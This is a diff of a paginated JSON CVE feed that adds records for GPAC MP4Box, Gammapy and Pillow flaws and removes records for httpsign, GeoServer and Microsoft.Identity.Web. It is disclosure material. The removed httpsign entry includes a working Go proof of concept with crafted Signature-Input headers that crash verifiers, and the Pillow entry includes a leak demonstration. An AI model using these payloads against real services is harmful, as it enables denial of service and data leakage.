@@ -6,951 +6,899 @@
     "page": 133,
     "pageSize": 50,
     "totalPages": 305,
-    "totalItems": 15219,
+    "totalItems": 15221,
     "hasNextPage": true,
     "hasPrevPage": true
   },
   "cves": [
     {
-      "id": "CVE-2026-73859",
-      "summary": "### Summary\n`httpsign` parses the client-supplied `Signature-Input` header as an RFC 8941 inner list and later iterates the attacker's component list to build the signature base. Several `field` accessors (`associatedRequest`, `structuredField`, `binarySequence`, `trailer`, `optional`) perform unchecked `v.(bool)` type assertions on component parameters. Because RFC 8941 permits any bare-item type as a parameter value, a single crafted component such as `\"x\";req=1` causes an `interface conversion` panic inside `VerifyRequest`/`VerifyResponse` before any cryptographic check is reached. A remote, unauthenticated attacker can crash any process that calls these functions outside a panic-recovering goroutine — including the library's own `Client`.\n\n### Details\n**Affected versions:** `<= v0.5.1` (latest at time of writing).\n\n`verifyMessage` receives the parsed attacker-controlled component list in `psiSig.fields` and passes it directly to `generateSignatureBase` after only a coverage check (`contains`, which uses the safe comma-ok `field.name()`) and outer-parameter policy checks:\n\n`signatures.go` (around lines 648–662):\n```go\nfunc verifyMessage(config VerifyConfig, verifier Verifier, message, assocMessage *parsedMessage,\n    fields Fields, wantSigRaw []byte, psiSig *psiSignature) (string, error) {\n    filtered := filterOptionalFields(fields, message, assocMessage)\n    if !(psiSig.fields.contains(&filtered)) {\n        return \"\", fmt.Errorf(\"actual signature does not cover all required fields\")\n    }\n    err := applyVerificationPolicy(*message, psiSig, config)\n    ...\n    signatureBase, err := generateSignatureBase(message, assocMessage, psiSig.fields, psiSig.origSigParams)\n```\n\n`generateSignatureBase` then calls `c.associatedRequest()` on every attacker-supplied component (`signatures.go` line ~117), and `generateFieldValues` calls `f.structuredField()`, `f.binarySequence()`, `f.trailer()` on header components (`signatures.go` line ~150). These accessors are defined in `fields.go` (lines 214–237) and all assert `bool` without a comma-ok:\n\n```go\nfunc (f field) structuredField() bool {\n    v, ok := f.Params.Get(\"sf\")\n    return ok && v.(bool)\n}\n\nfunc (f field) binarySequence() bool {\n    v, ok := f.Params.Get(\"bs\")\n    return ok && v.(bool)\n}\n\nfunc (f field) trailer() bool {\n    v, ok := f.Params.Get(\"tr\")\n    return ok && v.(bool)\n}\n\nfunc (f field) optional() bool {\n    v, ok := f.Params.Get(\"optional\")\n    return ok && v.(bool)\n}\n\nfunc (f field) associatedRequest() bool {\n    v, ok := f.Params.Get(\"req\")\n    return ok && v.(bool)\n}\n```\n\n`parseSignatureInput` (`signatures.go` lines 874–902) uses `httpsfv.UnmarshalDictionary`, which faithfully decodes any RFC 8941 bare-item — integer, string, token, byte-sequence — as the parameter value. Nothing on the verify path validates the parameter types before the assertions fire. (`applyFieldConstraints` exists but is only called from the sign path.)\n\n**Data flow to panic:**\n1. Attacker sends `Signature-Input: sig1=(\"@method\" \"x\";req=1);created=<now>` and any `Signature: sig1=:AAAA:`.\n2. `extractSignatureFields` → `parseSignatureInput` decodes the inner list; the second item is stored as a `field` whose `req` param has value `int64(1)`.\n3. `psiSig.fields.contains(&filtered)` passes because the verifier's required components (e.g. `\"@method\"`) are present.\n4. `applyVerificationPolicy` passes because `created` is fresh (default policy).\n5. `generateSignatureBase` iterates `psiSig.fields`; on the second item it calls `c.associatedRequest()` → `v.(bool)` on `int64(1)` → **panic: interface conversion: interface {} is int64, not bool**.\n\nThe panic occurs before `verifySignature`, so no key knowledge is required.\n\nNote: earlier versions of the library additionally panicked on non-string component *values* (e.g. an integer item `123`) via `headerName()`/`dictHeader()`. Those were hardened with comma-ok assertions, but the boolean-flag accessors listed above were not, so the same vulnerability class remains reachable in v0.5.1.\n\n### PoC\n```\ngo mod init poc\ngo get github.com/yaronf/httpsign@v0.5.1\ngo run .\n```\n\n```go\npackage main\n\nimport (\n        \"bytes\"\n        \"fmt\"\n        \"net/http\"\n        \"runtime/debug\"\n        \"time\"\n\n        \"github.com/yaronf/httpsign\"\n)\n\nfunc main() {\n        key := bytes.Repeat([]byte(\"k\"), 64)\n        verifier, err := httpsign.NewHMACSHA256Verifier(key, nil,\n                httpsign.Headers(\"@method\")) // require @method to be covered (typical)\n        if err != nil {\n                panic(err)\n        }\n\n        now := time.Now().Unix()\n\n        vectors := []struct {\n                name  string\n                sigIn string\n        }{\n                {\n                        \"non-bool 'req' param -> associatedRequest() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"x\";req=1);created=%d`, now),\n                },\n                {\n                        \"non-bool 'sf' param -> structuredField() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";sf=\"y\");created=%d`, now),\n                },\n                {\n                        \"non-bool 'bs' param -> binarySequence() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";bs=0);created=%d`, now),\n                },\n                {\n                        \"non-bool 'tr' param -> trailer() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";tr=*x*);created=%d`, now),\n                },\n        }\n\n        for _, v := range vectors {\n                req, _ := http.NewRequest(\"GET\", \"http://example.com/\", nil)\n                req.Header.Set(\"Host\", \"example.com\")\n                req.Header.Set(\"Signature-Input\", v.sigIn)\n                req.Header.Set(\"Signature\", \"sig1=:QUFBQQ==:\") // never reaches crypto verify\n\n                fmt.Printf(\"--- vector: %s\\n\", v.name)\n                fmt.Printf(\"    Signature-Input: %s\\n\", v.sigIn)\n                func() {\n                        defer func() {\n                                if r := recover(); r != nil {\n                                        fmt.Printf(\"    PANIC: %v\\n\", r)\n                                        _ = debug.Stack()\n                                }\n                        }()\n                        err := httpsign.VerifyRequest(\"sig1\", *verifier, req)\n                        fmt.Printf(\"    no panic; err=%v\\n\", err)\n                }()\n        }\n}\n```\n\nExpected output (v0.5.1):\n```\nvector: non-bool 'req' param -> associatedRequest() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"x\";req=1);created=1783103995\n    PANIC: interface conversion: interface {} is int64, not bool\nvector: non-bool 'sf' param -> structuredField() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";sf=\"y\");created=1783103995\n    PANIC: interface conversion: interface {} is string, not bool\nvector: non-bool 'bs' param -> binarySequence() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";bs=0);created=1783103995\n    PANIC: interface conversion: interface {} is int64, not bool\nvector: non-bool 'tr' param -> trailer() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";tr=*x*);created=1783103995\n    PANIC: interface conversion: interface {} is httpsfv.Token, not bool\n```\n\n### Impact\nAny application that verifies HTTP Message Signatures with this library is affected:\n\n- **Server side** (`VerifyRequest`, `WrapHandler` in `handler.go`): a single unauthenticated HTTP request triggers the panic. Under `net/http`'s default server the panic is recovered per-connection, resulting in an abrupt connection reset and a stack trace logged to stderr on every request (log-flooding / degraded service). Any deployment that calls `VerifyRequest` outside `net/http`'s per-request recovery — custom servers, gRPC/Connect interceptors, message-queue consumers, CLI verifiers — will terminate the process.\n- **Client side** (`Client.Do` → `verifyClientResponse` → `VerifyResponse`, `client.go` line ~96): there is no `recover()`, so a malicious or compromised upstream server can crash the client process outright with a single crafted response.\n\nPreconditions are minimal: the attacker only needs to know (or guess) the signature label and include the verifier's required components alongside the poison component with a fresh `created` timestamp. No signing key or valid signature is required, since the panic fires before `verifySignature`.\n\n**Suggested fix:** use the two-value form for every type assertion in `fields.go` (`v, ok := p.(bool); return ok && v`), matching the pattern already applied to `headerName()`/`dictHeader()`/`queryParam()`.",
+      "id": "CVE-2026-134693",
+      "summary": "GPAC MP4Box through 26.07.0 contains a NULL pointer dereference vulnerability in gf_sg_proto_create_node() in src/scenegraph/vrml_proto.c when cloning PROTO instances. Attackers can craft an XMT scene declaring more PROTO interface fields than the cloned instance supplies, crashing MP4Box when a user opens the file.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134693",
+        "https://github.com/gpac/gpac/issues/3885",
+        "https://github.com/gpac/gpac/commit/f5dcb1f005ac0d69a9a9f9e1d80f07ec98bbc72a",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/vrml_proto.c#L774-L781",
+        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/213/213_gf_sg_proto_create_node_scenegraph_vrml_proto_c_821"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134696",
+      "summary": "GPAC MP4Box through 26.07.0 contains a use-after-free vulnerability in gf_sg_proto_del that allows attackers to free PROTOs still owned by another scene command via the GF_SG_PROTO_DELETE handler. Attackers can craft an XMT scene that declares a PROTO in one command and deletes it by ID in another, crashing MP4Box and corrupting heap memory when opened.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134696",
+        "https://github.com/gpac/gpac/issues/3881",
+        "https://github.com/gpac/gpac/issues/3938",
+        "https://github.com/gpac/gpac/commit/6d198eda188c0e813ac32a078ddb7546a2dc4368",
+        "https://github.com/gpac/gpac/commit/a6954817dbdc4a5c9c2e9f7ea7d6b26ea8f057b1"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134692",
+      "summary": "GPAC MP4Box through 26.07.0 contains a use-after-free vulnerability because xmt_find_node() in loader_xmt.c resolves DEF names without verifying the node belongs to the current scene graph. Attackers can craft an XMT scene reusing a PROTO node across graphs, causing gf_node_unregister() to read freed memory during teardown, crashing MP4Box and corrupting heap memory.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134692",
+        "https://github.com/gpac/gpac/issues/3865",
+        "https://github.com/gpac/gpac/commit/c3aa04432e63e0f19b41f5c898a9073eaf6b5815",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scene_manager/loader_xmt.c#L720-L733",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/vrml_proto.c#L126-L130"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134686",
+      "summary": "GPAC MP4Box through 26.07.0 contains a type confusion vulnerability in gf_sg_command_apply() in src/scenegraph/commands.c that misinterprets single node values as child lists for MFNode field replace commands. Attackers can supply a crafted XMT scene that causes an invalid node pointer to be dereferenced by gf_node_register(), crashing MP4Box for denial of service.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134686",
+        "https://github.com/gpac/gpac/issues/3848",
+        "https://github.com/gpac/gpac/commit/6fc2832ba83467bbf89349395e89de1353ab5b77",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/commands.c#L263-L280",
+        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/203/203_gf_node_register_scenegraph_base_scenegraph_c_830"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134691",
+      "summary": "GPAC MP4Box through 26.07.0 contains a heap use-after-free vulnerability in gf_event_target_get_node() because destroyed node event targets remain in media object lists. Attackers can supply a crafted XMT scene with nodes such as InputSensor to trigger freed memory reads during gf_scene_disconnect(), crashing the process or corrupting heap memory.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134691",
+        "https://github.com/gpac/gpac/issues/3846",
+        "https://github.com/gpac/gpac/commit/ef6a5b7e740d119ca00ec15c57a7ed0554e5b2db",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/media_object.c#L1667-L1672",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/scene.c#L455-L462"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134687",
+      "summary": "GPAC MP4Box through 26.07.0 contains a NULL pointer dereference vulnerability in gf_sg_command_apply() in src/scenegraph/commands.c when handling MFNode field replace commands. Attackers can supply a crafted XMT scene with an MFNode field replace command lacking a node value to crash MP4Box, causing denial of service.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134687",
+        "https://github.com/gpac/gpac/issues/3844",
+        "https://github.com/gpac/gpac/commit/3593988de4510d84740a3ec25e06e2803487fd11",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/commands.c#L263-L280",
+        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/199/199_gf_sg_command_apply_scenegraph_commands_c_273"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134699",
+      "summary": "GPAC MP4Box through 26.07.0 contains a type confusion vulnerability in src/compositor/mpeg4_text.c that allows heap out-of-bounds reads by casting a Text node's fontStyle field to M_FontStyle unchecked. Attackers can craft an XMT/BIFS scene placing a smaller node like Face in fontStyle, causing build_text to read past the allocation and crash MP4Box.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134699",
+        "https://github.com/gpac/gpac/issues/3883",
+        "https://github.com/gpac/gpac/commit/19f828998b1dc5fd63fbdf4e894e469d79c963b7",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/mpeg4_text.c#L210-L217",
+        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/211/211_build_text_compositor_mpeg4_text_c_217"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134695",
+      "summary": "GPAC MP4Box through 26.07.0 contains an out-of-bounds read vulnerability in avi_parse_input_file() in src/media_tools/avilib.c that increments track counters before checking AVI_MAX_TRACKS. Attackers can supply a crafted AVI file declaring a ninth audio stream, causing AVI_audio_format and AVI_close() to access track[8] and crash the process.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134695",
+        "https://github.com/gpac/gpac/issues/3901",
+        "https://github.com/gpac/gpac/commit/2a94e8935720ed36b9ebcf9db0c0a1fd888890a4",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/media_tools/avilib.c#L1777-L1790",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/media_tools/avilib.c#L2048-L2058"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134689",
+      "summary": "GPAC MP4Box through 26.07.0 contains a NULL pointer dereference vulnerability in JSScript_LoadVRML() in src/scenegraph/vrml_js.c that reads unchecked script_text pointers of Script node url entries. Attackers can supply a crafted XMT scene loading a Script node whose url entry lacks script text, crashing MP4Box and causing denial of service.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134689",
+        "https://github.com/gpac/gpac/issues/3838",
+        "https://github.com/gpac/gpac/commit/3593988de4510d84740a3ec25e06e2803487fd11",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/vrml_js.c#L4134-L4137",
+        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/192/192_JSScript_LoadVRML_scenegraph_vrml_js_c_4137"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134700",
+      "summary": "GPAC MP4Box through 26.07.0 contains a use-after-free vulnerability in the XMT loader that allows scene commands to reference PROTO sub-graph nodes freed by a scene replace command. Attackers can supply a crafted XMT file that causes gf_node_get_field() and gf_node_unregister() to access freed memory, crashing MP4Box and potentially corrupting heap memory.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134700",
+        "https://github.com/gpac/gpac/issues/3843",
+        "https://github.com/gpac/gpac/issues/3845",
+        "https://github.com/gpac/gpac/issues/3904",
+        "https://github.com/gpac/gpac/issues/3940"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134694",
+      "summary": "Gammapy through 2.1 contains a code injection vulnerability in WcsGeom.from_header() that passes the WCSSHAPE FITS header card to eval(). Attackers can supply a crafted .fits file with a Python expression in WCSSHAPE, executing code as the user who loads it via Map.read().",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134694",
+        "https://github.com/gammapy/gammapy/issues/7086",
+        "https://github.com/gammapy/gammapy/commit/1be273b648e814c0605d8f3610d056c9c62130ca",
+        "https://github.com/gammapy/gammapy/blob/v2.1/gammapy/maps/wcs/geom.py",
+        "https://www.vulncheck.com/advisories/gammapy-through-2.1-code-injection-via-wcsshape-fits-header-card"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134676",
+      "summary": "GPAC MP4Box through 26.07.0 contains a heap use-after-free vulnerability in gf_odm_disconnect() in src/compositor/object_manager.c caused by a deferred scene_ns_remove_object task holding a raw object manager pointer. Attackers can supply a crafted XMT scene whose commands delete a Background2D node, freeing the object manager early to crash the process and corrupt heap memory.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134676",
+        "https://github.com/gpac/gpac/issues/3835",
+        "https://github.com/gpac/gpac/commit/f6e7fdaab515a4e70094f6cf3068ddac20edf7c5",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/object_manager.c#L146-L148",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/scene_ns.c#L429-L434"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-134682",
+      "summary": "GPAC MP4Box through 26.07.0 contains a use-after-free vulnerability in scene graph teardown that allows attackers to trigger access to freed memory via crafted scene files. A node shared across multiple PROTO node_code lists is freed by gf_sg_reset(), and gf_sg_proto_del() then calls gf_node_unregister() on the dangling pointer, crashing MP4Box.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-11-22",
+      "modified": "2026-11-22",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-134682",
+        "https://github.com/gpac/gpac/issues/3833",
+        "https://github.com/gpac/gpac/commit/f6e7fdaab515a4e70094f6cf3068ddac20edf7c5",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/base_scenegraph.c#L718-L722",
+        "https://github.com/gpac/gpac/blob/v26.07.0/src/scenegraph/vrml_proto.c#L114-L120"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0437",
+      "summary": "Buffer overflow in the CyberPatrol daemon \"cyberdaemon\" used in gauntlet and WebShield allows remote attackers to cause a denial of service or execute arbitrary commands.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2000-05-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0249.html",
+        "http://www.osvdb.org/322",
+        "http://www.pgp.com/jump/gauntlet_advisory.asp",
+        "http://www.securityfocus.com/bid/1234",
+        "http://www.tis.com/support/cyberadvisory.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0450",
+      "summary": "Vulnerability in bbd server in Big Brother System and Network Monitor allows an attacker to execute arbitrary commands.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2026-12-09",
-      "modified": "2026-12-09",
-      "cwe": {
-        "cwe_id": "CWE-20",
-        "name": "Improper Input Validation"
-      },
+      "published": "2000-05-18",
+      "modified": null,
+      "cwe": null,
       "references": [
-        "https://github.com/yaronf/httpsign/security/advisories/GHSA-6wwm-chj6-h3p2",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-73859",
-        "https://github.com/yaronf/httpsign/commit/55dde1a28a1b9d2fc9334f6c93d8e30cee2ac0de",
-        "https://github.com/yaronf/httpsign/releases/tag/v0.5.2",
-        "https://github.com/advisories/GHSA-6wwm-chj6-h3p2"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0216.html",
+        "http://www.securityfocus.com/bid/1257",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0216.html",
+        "http://www.securityfocus.com/bid/1257"
       ],
-      "vulnerableProducts": [
-        "github.com/yaronf/httpsign go"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2024-35233",
-      "summary": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on\nWindows remained affected.\n\n### Mitigation\n\nRestrict the directories administrators can use with the [filesystem sandbox](https://docs.geoserver.org/stable/en/user/security/sandbox/)\n(`GEOSERVER_FILESYSTEM_SANDBOX`), keeping web application folders outside it.\n\nUse an [external data directory](https://docs.geoserver.org/stable/en/user/datadirectory/setting/), and run the\nservlet container so it cannot write to its own web application folders.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.0\n* GeoServer 2.28.5\n* GeoServer 2.27.6\n\nUploaded coverage store files are now checked for type before they are written, rejecting scripts and other files\nthat are not supported data formats. No manual steps required. The check can be turned off with\n`GS_FILETYPES_UNRESTRICTED=true`, which is not recommended.",
-      "cvssScore": 9.1,
-      "severity": "Critical",
-      "published": "2026-12-09",
-      "modified": "2026-12-09",
-      "cwe": {
-        "cwe_id": "CWE-22",
-        "name": "Improper Limitation of a Pathname to a Restricted Directory"
-      },
-      "references": [
-        "https://github.com/geoserver/geoserver/security/advisories/GHSA-hw87-7mx2-47cw",
-        "https://nvd.nist.gov/vuln/detail/CVE-2024-35233",
-        "https://github.com/geoserver/geoserver/pull/9401",
-        "https://github.com/geoserver/geoserver/commit/10dbca069709e0c56b8f50751b25fbccac13a107",
-        "https://github.com/geoserver/geoserver/commit/d37b5a5742cc61ee4d9f761ba36b7dad3d70aea0"
-      ],
-      "vulnerableProducts": [
-        "org.geoserver:gs-restconfig maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-80092",
-      "summary": "### Impact\n\nThis update improves user-context isolation for ASP.NET Core and OWIN web applications that use `Microsoft.Identity.Web` for interactive sign-in and delegated calls to downstream APIs.\n\nApplications using the affected sign-in and downstream API flow should upgrade. The potential impact depends on the application's functionality, the downstream APIs it calls, and the delegated permissions available to signed-in users.\n\nAPI-only applications, applications using application-only credentials, and services that do not use this interactive web-application flow are not affected.\n\n### Patches\n\nThe issue is fixed in `Microsoft.Identity.Web` 3.16.0 and 4.16.1. Applications should upgrade to the fixed version for their supported major version, then rebuild and redeploy.\n\nThe update strengthens how signed-in user context is associated with delegated downstream API access. No application configuration or public API changes are required, and no change to normal sign-in or downstream API behavior is expected.\n\n### Workarounds\n\nThere is no supported workaround for affected applications other than upgrading to a fixed version, rebuilding, and redeploying.\n\n### References\n\n- [Microsoft.Identity.Web on NuGet.org](https://www.nuget.org/packages/Microsoft.Identity.Web)\n- [Microsoft.Identity.Web repository](https://github.com/AzureAD/microsoft-identity-web)",
-      "cvssScore": 5.3,
+      "id": "CVE-2000-0452",
+      "summary": "Buffer overflow in the ESMTP service of Lotus Domino Server 5.0.1 allows remote attackers to cause a denial of service via a long MAIL FROM command.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2026-12-09",
-      "modified": "2026-12-09",
+      "published": "2000-05-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0219.html",
+        "http://www.osvdb.org/321",
+        "http://www.securityfocus.com/bid/1229",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0219.html",
+        "http://www.osvdb.org/321"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-114501",
+      "summary": "### Summary\n\nWhen [`PILLOW_ALIGNMENT`](https://pillow.readthedocs.io/en/stable/reference/block_allocator.html#memory-pools) is set above 1, exporting an image to Arrow returns uninitialized heap memory mixed in with the pixel data. That memory can include pixels from images the process freed earlier. \n\n### Details\n\nWith an alignment above 1, the default allocator pads each row up to `aligned_linesize` and starts the first row at an aligned offset into the block. It then exports `im->blocks[0].ptr` as `xsize * ysize` tightly packed pixels, so exported data includes the padding bytes, and can include a few bytes from before the first row.\n\nTested vulnerable on 11.2.1, 12.3.0, 4c1ed27a5.\n\n### PoC\n\nWhether things leak may depend on allocator configuration. This does show a leak on my Mac.\n\n```python\nimport os\n\nos.environ[\"PILLOW_ALIGNMENT\"] = \"64\"\n\nfrom PIL import Image\n\n# Image A: 64 px wide, so its rows fill the whole aligned stride\na = Image.new(\"L\", (64, 40), 0x41).transpose(Image.Transpose.FLIP_LEFT_RIGHT)\ndel a\n\n# Image B: 61 px wide, so each row has 3 bytes of padding; its pixels are all 0\nb = Image.new(\"L\", (61, 40), 0).transpose(Image.Transpose.FLIP_LEFT_RIGHT)\n\ntry:\n    exported = Image.fromarrow(b, b.mode, b.size).tobytes()\nexcept ValueError as e:\n    print(\"Not vulnerable:\", e)\nelse:\n    if leaked := len(exported) - exported.count(0):\n        raise RuntimeError(f\"{leaked} of {len(exported)} exported bytes are not B's pixels\")\n```\n\n### Impact\n\nInformation disclosure for applications that set `PILLOW_ALIGNMENT` and export images to Arrow. Likely any image whose row length isn't a multiple of the alignment will do. In a service handling several users' images, one user's exported data can contain pixels from another user's image, or other stale heap contents.",
+      "cvssScore": 6.3,
+      "severity": "Medium",
+      "published": "2026-10-23",
+      "modified": "2026-10-23",
       "cwe": {
-        "cwe_id": "CWE-302",
-        "name": "Authentication Bypass by Assumed-Immutable Data"
+        "cwe_id": "CWE-226",
+        "name": "Sensitive Information in Resource Not Removed Before Reuse"
       },
       "references": [
-        "https://github.com/AzureAD/microsoft-identity-web/security/advisories/GHSA-699m-v2jh-245p",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-80092",
-        "https://github.com/AzureAD/microsoft-identity-web/commit/4de7d2613d0dad76c5b275bcb9c889928cf108da",
-        "https://github.com/AzureAD/microsoft-identity-web/commit/7ab125cea402de6019e541d22f8edde0f1835eeb",
-        "https://github.com/AzureAD/microsoft-identity-web/commit/7e765308c4f2120d013d3fdc1fe771ccc4d4ed8e"
+        "https://github.com/python-pillow/Pillow/security/advisories/GHSA-654x-cwwv-5j9c",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-114501",
+        "https://github.com/python-pillow/Pillow/pull/10172",
+        "https://github.com/python-pillow/Pillow/commit/19f64946eb247b973dd4560be7dea3bf979d2e6a",
+        "https://github.com/python-pillow/Pillow/releases/tag/13.0.0"
       ],
       "vulnerableProducts": [
-        "Microsoft.Identity.Web nuget",
-        "Microsoft.Identity.Web.OWIN nuget"
+        "Pillow pip"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-148965",
-      "summary": "This module lets you grant roles the ability to publish or unpublish content, per content type, without the *Administer content* permission.\n\nThe module doesn't sufficiently check access when changing the publication status of a specific translation.\n\nThis vulnerability is mitigated by the fact that the site must have multiple languages with translatable content, and an attacker must have one of the module's publish or unpublish permissions.",
+      "id": "CVE-1999-0760",
+      "summary": "Undocumented ColdFusion Markup Language (CFML) tags and functions in the ColdFusion Administrator allow users to gain additional privileges.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2001-03-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.allaire.com/handlers/index.cfm?ID=11714&Method=Full",
+        "http://www.securityfocus.com/bid/550",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3288",
+        "http://www.allaire.com/handlers/index.cfm?ID=11714&Method=Full",
+        "http://www.securityfocus.com/bid/550"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0784",
+      "summary": "Denial of service in Oracle TNSLSNR SQL*Net Listener via a malformed string to the listener port, aka NERP.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-03-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/1998_4/0764.html",
+        "http://archives.neohapsis.com/archives/bugtraq/1999_1/0056.html",
+        "http://archives.neohapsis.com/archives/ntbugtraq/1998/msg00536.html",
